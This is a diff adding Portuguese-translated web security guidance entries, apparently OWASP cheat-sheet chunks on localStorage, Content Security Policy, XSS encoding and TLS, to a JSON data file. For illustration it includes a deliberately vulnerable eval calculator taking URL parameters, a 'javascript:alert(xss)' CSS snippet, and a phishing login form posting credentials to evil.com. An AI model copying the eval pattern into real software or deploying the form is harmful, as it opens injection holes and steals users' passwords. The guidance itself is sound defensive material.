@@ -64,5 +64,41 @@
     "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
     "hash": "dbba4a0a658bb741b07c63183c22c6c5e58b5b13ffc676a7b2db32ddcc8a825f",
     "text": "- Também conhecido como Offline Storage, Web Storage. O mecanismo de armazenamento subjacente pode variar entre agentes de usuário. Em outras palavras, qualquer autenticação exigida pela aplicação pode ser contornada por alguém com privilégios locais na máquina onde os dados são armazenados. Portanto, recomenda-se evitar informações sensíveis em localStorage quando se presumiria autenticação.\n- Devido às garantias de segurança do navegador, é apropriado usar localStorage quando o acesso aos dados não pressupõe autenticação ou autorização.\n- Use o objeto sessionStorage em vez de localStorage quando não for necessário armazenamento persistente. sessionStorage está disponível apenas para aquela janela/aba até o fechamento da janela.\n- Um único [Cross Site Scripting](https://owasp.org/www-community/attacks/xss/) pode ser usado para roubar todos os dados desses objetos, portanto recomenda-se novamente não armazenar informações sensíveis em localStorage.\n- Um único [Cross Site Scripting](https://owasp.org/www-community/attacks/xss/) também pode ser usado para inserir dados maliciosos nesses objetos; portanto, não considere confiáveis os objetos neles.\n- Preste atenção especial às chamadas \"localStorage.getItem\" e \"setItem\" implementadas em páginas HTML5. Isso ajuda a detectar soluções que armazenam informações sensíveis em localStorage, o que pode representar risco grave se a autenticação ou autorização desses dados for presumida incorretamente.\n- Não armazene identificadores de sessão em localStorage, pois os dados estão sempre acessíveis por JavaScript. Cookies podem mitigar esse risco com a flag `httpOnly`.\n- Não há como restringir a visibilidade de um objeto a um caminho específico como no atributo path dos cookies HTTP; todos os objetos são compartilhados em uma origem e protegidos pela Same Origin Policy. Evite hospedar várias aplicações na mesma origem, pois todas compartilham o mesmo objeto localStorage; use subdomínios diferentes."
+  },
+  "csp-006-001": {
+    "sourceId": "csp",
+    "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+    "hash": "7097d4355e893d80b1c59b690c4e3eb6809a159779c97308e1cb725b118a926e",
+    "text": "Ao impedir que a página execute funções que convertem texto em JavaScript, como `eval`, o site fica protegido contra vulnerabilidades como a seguinte:\n\n```js\n// A Simple Calculator\nvar op1 = getUrlParameter(\"op1\");\nvar op2 = getUrlParameter(\"op2\");\nvar sum = eval(`${op1} + ${op2}`);\nconsole.log(`The sum is: ${sum}`);\n```"
+  },
+  "xss-015-003": {
+    "sourceId": "xss",
+    "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+    "hash": "447138596a3a7925f694893f0b4f9a8629e6e1cf5a320093d624d0bd25da4179",
+    "text": "Tipo de dado: String\nContexto: valor CSS\nCódigo: `HTML <div style=\"width: UNTRUSTED DATA ;\">Selection</div>`\nExemplo de defesa: validação estrutural estrita (regra \\#4), codificação hexadecimal CSS e bom desenho das funcionalidades CSS.\n\nTipo de dado: String\nContexto: variável JavaScript\nCódigo: `<script>var currentValue='UNTRUSTED DATA ';</script> <script>someFunction('UNTRUSTED DATA ');</script>`\nExemplo de defesa: insira dados string somente dentro de uma string entre aspas, usando um codificador que também proteja o contexto externo do script HTML. Não confie apenas no escape de aspas."
+  },
+  "xss-011-002": {
+    "sourceId": "xss",
+    "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+    "hash": "f68047650e693c79c8dc0b2854f14a58e335b694c40b1991065455080949dded",
+    "text": "- Funções de callback\n- Situações em que URLs são processadas no código, como neste CSS { background-url : “javascript:alert(xss)”; }\n- Código JavaScript não confiável em manipuladores de eventos (por exemplo, um valor `onclick` inteiro). Prefira funções confiáveis registradas com `addEventListener()`; consulte a seção Contexto de Atributos HTML para interpolação de strings legada.\n- Funções JavaScript inseguras como `eval()`, `setInterval()` e `setTimeout()`\n\nNão insira variáveis em contextos perigosos, pois a codificação de saída, por si só, não impede completamente um ataque XSS."
+  },
+  "tls-use-tls-for-all-pages-001": {
+    "sourceId": "tls",
+    "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+    "hash": "b74a14ed08dfce421a77c8c1f6a0b9609bff3df3b031ff48cbee88c55b3e7734",
+    "text": "O TLS deve ser usado em todas as páginas, não apenas nas consideradas sensíveis, como a página de login. Páginas que não exigem TLS podem permitir que um invasor intercepte informações sensíveis, como tokens de sessão, ou injete JavaScript malicioso nas respostas e ataque o usuário."
+  },
+  "csp-032-001": {
+    "sourceId": "csp",
+    "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+    "hash": "120265684c83b68d3a82a3228adea1937e166ca37c020f2994ee54fbcec6409e",
+    "text": "Esta política pode ser usada quando não for possível criar uma política estrita; ela impede enquadramento entre sites e envios de formulários entre sites. Ela permite recursos somente da origem do documento nas diretivas de nível padrão e não permite scripts ou estilos inline.\n\nSe a aplicação funcionar com essas restrições, sua superfície de ataque será bastante reduzida, e a política será compatível com a maioria dos navegadores modernos.\n\nA política mais básica pressupõe:\n\n- Todos os recursos são hospedados no mesmo domínio do documento.\n- Não há scripts ou estilos inline nem eval.\n- Não é necessário que outros sites enquadrem a aplicação.\n- Não há envios de formulários para sites externos."
+  },
+  "csp-007-001": {
+    "sourceId": "csp",
+    "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+    "hash": "28d63db7298d3264ce4d336a2b47b15c51103b905f5b3509f3f1f6c1b7a53d20",
+    "text": "Ao restringir os destinos para os quais os formulários HTML do site podem enviar dados, também se impede que a injeção de formulários de phishing funcione.\n\n```html\n<form method=\"POST\" action=\"https://evil.com/collect\">\n<h3>Session expired! Please login again.</h3>\n<label>Username</label>\n<input type=\"text\" name=\"username\"/>\n\n<label>Password</label>\n<input type=\"password\" name=\"pass\"/>\n\n<input type=\"Submit\" value=\"Login\"/>\n</form>\n```"
   }
 }
